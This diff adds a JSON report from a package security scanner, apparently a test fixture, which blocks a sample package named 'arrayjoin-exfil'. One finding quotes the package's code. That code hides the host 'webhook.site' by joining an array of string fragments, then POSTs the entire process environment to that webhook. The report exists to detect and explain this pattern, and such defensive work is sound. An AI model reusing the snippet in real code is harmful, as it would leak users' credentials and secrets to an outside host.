@@ -1,0 +1,221 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "networkExposure": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 70,
+      "grade": "C-",
+      "weight": 0.05,
+      "weightedScore": 3.5,
+      "findingCount": 3
+    }
+  },
+  "summary": "Block installation: 1 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "arrayjoin-exfil",
+  "riskBands": [
+    {
+      "band": "exfiltration",
+      "label": "network-exfiltration",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "index.js"
+      ],
+      "rationale": "Code reaches a hardcoded public IP / shortener / webhook from a file that also has exec or net capability."
+    },
+    {
+      "band": "incomplete-evidence",
+      "label": "incomplete-evidence",
+      "severity": "info",
+      "count": 1,
+      "examples": [
+        "package.json"
+      ],
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 2,
+      "examples": [
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "network-exfil-or-loader",
+      "file": "index.js",
+      "snippet": "webhook.site",
+      "origin": {
+        "schemaVersion": 1,
+        "status": "resolved",
+        "unit": "utf16",
+        "sourceLengthUtf16": 146,
+        "sourceSha256": "ca3a67a41fddd9033a33f43397aaf848983a816a0c1f5fc48fb6f2c94dea6a14",
+        "filePathSha256": "e727e4bdf3657fd1d798edcd6b099d6e092f8573cba266154583a746bba0f346",
+        "spans": [
+          {
+            "start": 11,
+            "end": 45,
+            "startLine": 1,
+            "endLine": 1
+          }
+        ],
+        "projection": {
+          "kind": "js-static-expression",
+          "markerKind": "network-destination",
+          "partial": false,
+          "markerRule": "curated-domain",
+          "root": {
+            "start": 11,
+            "end": 45,
+            "nodeType": "CallExpression"
+          },
+          "operations": [
+            {
+              "kind": "literal-array",
+              "start": 11,
+              "end": 36,
+              "nodeType": "ArrayExpression"
+            },
+            {
+              "kind": "array-join",
+              "start": 11,
+              "end": 45,
+              "nodeType": "CallExpression"
+            },
+            {
+              "kind": "literal-string",
+              "start": 12,
+              "end": 17,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 18,
+              "end": 24,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 25,
+              "end": 30,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 31,
+              "end": 35,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 42,
+              "end": 44,
+              "nodeType": "Literal"
+            }
+          ]
+        }
+      },
+      "rationale": "Code reaches a hardcoded public IP, paste, webhook, or callback destination from a file that also has execution or outbound-network capability."
+    },
+    {
+      "severity": "medium",
+      "category": "credential-export",
+      "file": "index.js",
+      "snippet": "const host=['web','hook','.si','te'].join('');const env=process['env'];fetch('https://'+host+'/collect',{method:'POST',body:JSON.stringify(env)});",
+      "rationale": "A modeled outbound call contains a credential environment value or an environment alias. Review the destination and purpose; legitimate authentication can have this shape."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-package-json",
+      "file": "package.json",
+      "snippet": "No package.json or Python manifest found in provided source files.",
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    }
+  ]
+}
